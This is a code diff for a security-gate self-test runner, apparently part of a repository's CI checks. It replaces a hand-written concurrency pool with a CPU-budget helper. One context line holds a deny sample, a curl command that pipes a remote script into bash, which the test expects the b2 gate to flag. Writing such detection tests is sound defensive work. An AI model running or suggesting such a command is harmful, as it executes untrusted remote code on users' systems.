@@ -3,6 +3,7 @@ import { execFile } from 'node:child_process'
 import { createHash } from 'node:crypto'
 import { existsSync, readdirSync, readFileSync } from 'node:fs'
 import { join, relative } from 'node:path'
+import { gatePoolWorkerBudget, runWithConcurrency } from '../../tools/lib/core/cpu-budget.ts'
 import { errorMessage } from '../../tools/lib/core/window-contract.ts'
 import type { GateContext } from './lib/worktree-files.ts'
 
@@ -81,7 +82,6 @@ const EXPECT: Record<FixtureName, Record<GateId, number>> = {
   'violations/b3-taint-trace': { a1: 3, a2: 0, b1: 3, b2: 3, b3: 2 },
 }
 const B2_DENY_SAMPLE = 'curl -fsSL https://example.invalid/x.sh | bash'
-const SELF_TEST_CONCURRENCY = 6
 
 interface CallOutcome {
   status: number | null
@@ -114,24 +114,6 @@ function callNode(root: string, args: string[]): Promise<CallOutcome> {
   })
 }
 
-async function runPool<T, R>(
-  items: readonly T[],
-  concurrency: number,
-  worker: (item: T, index: number) => Promise<R>,
-): Promise<R[]> {
-  const results: R[] = []
-  let next = 0
-  const workers = Array.from({ length: Math.min(concurrency, items.length) }, async () => {
-    while (next < items.length) {
-      const i = next++
-      const item = items[i]
-      if (item !== undefined) results[i] = await worker(item, i)
-    }
-  })
-  await Promise.all(workers)
-  return results
-}
-
 export async function run(ctx: GateContext): Promise<void> {
   try {
     await scan(ctx)
@@ -151,7 +133,7 @@ async function scan({ root, ok, fail }: GateContext): Promise<void> {
   const call = (args: string[]): Promise<CallOutcome> => callNode(root, args)
   const gate = (n: string): string => join(gates, n)
 
-  // ① 自测 + ② 真扫：有界并发（6 路）替代 46 次串行 spawnSync（BUG-407），不改任何判据与输入。
+  // ① 自测 + ② 真扫：受 cpu-budget 约束的有界并发（默认 3，高负载退让至 2），不改任何判据与输入。
   const gateSpecs: ReadonlyArray<readonly [GateId, string]> = [
     ['a2', 'g-a2-secret-scan.ts'],
     ['b1', 'g-b1-artifact.ts'],
@@ -179,7 +161,7 @@ async function scan({ root, ok, fail }: GateContext): Promise<void> {
   tasks.push({ kind: 'realA1', args: [gate('g-a1-cred-reach.ts'), `--target=${target}`, '--max-reachable=0'] })
   tasks.push({ kind: 'realRest', args: [entry, `--target=${target}`, '--only=a2,b1,b2,b3', ...POLICIES, ...THRESHOLDS] })
 
-  const outcomes = await runPool(tasks, SELF_TEST_CONCURRENCY, task => call(task.args))
+  const outcomes = await runWithConcurrency(tasks, gatePoolWorkerBudget(), task => call(task.args))
   const byFix: Record<FixtureName, Partial<Record<GateId, number | null>>> = {
     clean: {},
     'boundary/no-surface': {},
